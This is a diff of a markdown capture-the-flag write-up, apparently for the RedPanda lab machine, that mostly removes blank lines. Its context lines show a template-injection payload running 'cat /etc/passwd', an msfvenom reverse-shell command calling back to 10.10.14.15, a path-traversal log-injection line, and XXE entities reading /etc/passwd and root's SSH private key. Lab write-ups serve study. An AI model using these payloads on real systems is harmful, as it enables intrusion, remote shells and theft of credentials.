@@ -69,7 +69,6 @@ I used it to generate a payload that runs 'cat /etc/passwd', then I modified the
 This is the generated payload (broken down for "readability").
 
 ```java
-
 *{T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime()
 .exec(T(java.lang.Character).toString(99).concat(T(java.lang.Character).toString(97))
 .concat(T(java.lang.Character).toString(116)).concat(T(java.lang.Character).toString(32))
@@ -94,9 +93,8 @@ This was the result:
 
 <details>
   <summary>panda_exploit.py (click to expand)</summary>
-<p>
-```python
 
+```python
 #!/usr/bin/python3
 from cmd import Cmd
 import urllib.parse, argparse, requests
@@ -184,7 +182,7 @@ except KeyboardInterrupt:
 	quit()
 
 ```
-</p>
+
 </details>
 
 ### Getting a reverse shell, getting the user flag
@@ -200,7 +198,6 @@ So I tried generating an ELF shell (with msfvenom), moving it to the server and 
 First, we generate the shell by using msfvenom
 
 ```bash
-
 msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.15 LPORT=1337 CMD=/bin/bash -f elf -o shell
 ```
 
@@ -253,7 +250,6 @@ We can confirm that the credit_score app runs by using [pspy](https://github.com
 We get thee code for the credit_score app by using SCP and we start reading it.
 
 ```java
-
 public static void main(String[] args) throws JDOMException, IOException, JpegProcessingException {
 	File log_fd = new File("/opt/panda_search/redpanda.log");
 	Scanner log_reader = new Scanner(log_fd);
@@ -284,8 +280,6 @@ A very notable thing there is that the line that builds the xmlPath is vulnerabl
 Now, let's check out how the artist name is obtained.   
 
 ```java
-
-
 public static String getArtist(String uri) throws IOException, JpegProcessingException
 {
 	String fullpath = "/opt/panda_search/src/main/resources/static" + uri;
@@ -313,8 +307,6 @@ We can manipulate those by using [exiftool](https://exiftool.org/).
 Now, let's see how a view is added to the artist's file.
 
 ```java
-
-
 public static void addViewTo(String path, String uri) throws JDOMException, IOException
 {
 	SAXBuilder saxBuilder = new SAXBuilder();
@@ -404,7 +396,6 @@ The attack is triggered by the line being added to the logs (by using echo from 
 This is the command that we are using to inject the log that triggers the exploit:
 
 ```bash
-
 echo '304||10.10.14.15||Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.5060.53 Safari/537.36||/../../../../../../tmp/1337.jpg' > /opt/panda_search/redpanda.log
 ```
 
@@ -418,12 +409,10 @@ We can now tweak this in order to get the SSH key for the root user.
 Now we can alter the payload and get the private key used by the root account.
 For that we'll replace this line
 ```xml
-
 <!DOCTYPE foo [<!ENTITY example SYSTEM "/etc/passwd"> ]>
 ```
 With this one 
 ```xml
-
 <!DOCTYPE foo [<!ENTITY example SYSTEM "/root/.ssh/id_rsa"> ]>
 ```
 
